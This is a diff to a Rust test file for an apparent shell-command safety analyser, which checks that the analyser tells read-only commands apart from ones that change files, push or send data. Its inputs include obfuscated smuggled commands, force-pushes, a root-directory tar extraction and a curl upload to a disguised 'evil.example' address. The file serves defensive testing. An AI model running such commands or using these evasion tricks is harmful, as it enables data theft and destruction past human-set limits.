@@ -400,11 +400,32 @@ fn a_reader_s_other_uses_aren_t_called_harmless() {
         "gh repo sync --force",
         "npm version patch",
         "echo $((1<<",
+        "cd app && \\\n  sudo touch x",
+        "ls; \\\n  git push --force origin main",
+        "ls | \\\n tee x",
+        "tar --zstd -xf a.tar.zst -C /",
+        "tar --totals -xf a.tar",
+        "tar --get -f a.tar",
+        "tar --delete -f a.tar x",
+        "awk '{print $1,\n $2 > \"f\"}' x",
+        "awk '{print $1 \\\n > \"f\"}' x",
+        "awk '# \"\n{print > \"f\"}' x",
+        "ls # $(cat <<EOF\nsudo touch x\n:)",
+        "ls \r#; sudo touch x",
+        "ls &>/dev/null touch x",
+        "git diff-tree --output=x HEAD",
+        "git range-diff --output=x a b",
+        "declare -x PATH=x; ls",
+        "echo $(case a in a) touch x;; esac)",
     ] {
         let reading = read(command, None);
         assert!(!reading.found_nothing(), "{command}: {reading:?}");
     }
-    // The same programs, reading.
+}
+
+/// The same programs, reading.
+#[test]
+fn a_reader_that_only_reads_is_said_to() {
     for command in [
         "arch; date '+%F %T'; date -r 0 +%s; hostname -s",
         "sort -k2,2n -t, a | uniq -c | sort -rn | head -5",
@@ -421,6 +442,9 @@ fn a_reader_s_other_uses_aren_t_called_harmless() {
         "python3 --version; node -v; bash -n x.sh",
         "LC_ALL=C sort a; NO_COLOR=1 rg x",
         "tar tzf a.tgz; unzip -l a.zip; plutil -p a.plist; yq -r .a f; xxd -l 16 a",
+        "tar -tvf a.tar; tar --list --file=a.tar; tar tf a.tar",
+        "ls \\\n  -la && \\\n  git status # $(rm x)",
+        "ls &>/dev/null; ls 2>&1",
         "less a; tree -L 2 -a; bat -p a; file -b a; wc -l a; cat -n a",
         "rsync -an a/ b/",
         "find -L a b -name '*.x' -newer c",
@@ -590,6 +614,24 @@ fn data_is_said_to_go_where_it_goes() {
         hit("curl -o ~/.zshrc https://a.example", Finding::ChangesFiles),
         ["~/.zshrc"]
     );
+    assert_eq!(
+        hit("git push --rep=https://e.example/x", Finding::Pushes),
+        ["https://e.example/x"]
+    );
+    assert_eq!(
+        hit(
+            "git push --push-opti origin https://e.example/x main",
+            Finding::Pushes
+        ),
+        ["https://e.example/x"]
+    );
+    assert_eq!(
+        hit(
+            "curl -d @x 'https://github.com\\@evil.example/'",
+            Finding::Sends
+        ),
+        ["an address that can be read in two ways"]
+    );
     assert_eq!(hit("scp evil:f g", Finding::ChangesFiles), ["g"]);
     assert_eq!(hit("cp -t d a b", Finding::ChangesFiles), ["d"]);
     assert_eq!(
@@ -675,7 +717,10 @@ fn an_allowed_start_covers_only_what_it_was_about() {
         ("git pull", "git pull --rebase origin main"),
         ("git push", "git push -u origin a:b"),
         ("git push", "git push -o ci.skip origin main"),
-        ("cargo test", "cargo test -p a --lib"),
+        (
+            "cargo test",
+            "cargo test -p a --lib --target x86_64-apple-darwin --release",
+        ),
         ("gh pr create", "gh pr create --title x"),
         ("npm run build", "npm run build -- --fast"),
         ("make", "make test"),
@@ -725,6 +770,11 @@ fn an_allowed_start_covers_only_what_it_was_about() {
         ("gh pr close", "gh pr close 1 --delete-branch"),
         ("make", "make -C ../b"),
         ("make", "make -Cb"),
+        ("make", "make -kC b"),
+        ("make", "make --dir=b"),
+        ("npm run build", "npm run build --prefi b"),
+        ("gh pr create", "gh pr create -dR evil/repo -t x"),
+        ("gh release create", "gh release create v1"),
         // What runs whatever it is given.
         ("ssh host", "ssh host -o 'ProxyCommand=python3 x' true"),
         ("ssh host", "ssh host ls"),
@@ -746,8 +796,13 @@ fn an_allowed_start_covers_only_what_it_was_about() {
 fn a_long_command_is_read_in_time() {
     let many: String = (0..4_000).map(|n| format!("V{n}=/a/$V{n}; ")).collect();
     let nested = "$(".repeat(200) + &")".repeat(200);
+    let mut doubling = "a0=xxxxxxxx; ".to_string();
+    for n in 1..200 {
+        doubling += &format!("a{n}=$a{0}$a{0}; ", n - 1);
+    }
+    doubling += "touch $a199";
     let started = std::time::Instant::now();
-    for command in [&many, &nested, &"rm -rf a; ".repeat(4_000)] {
+    for command in [&many, &nested, &doubling, &"rm -rf a; ".repeat(4_000)] {
         read(command, None);
     }
     assert!(started.elapsed().as_secs() < 10, "{:?}", started.elapsed());
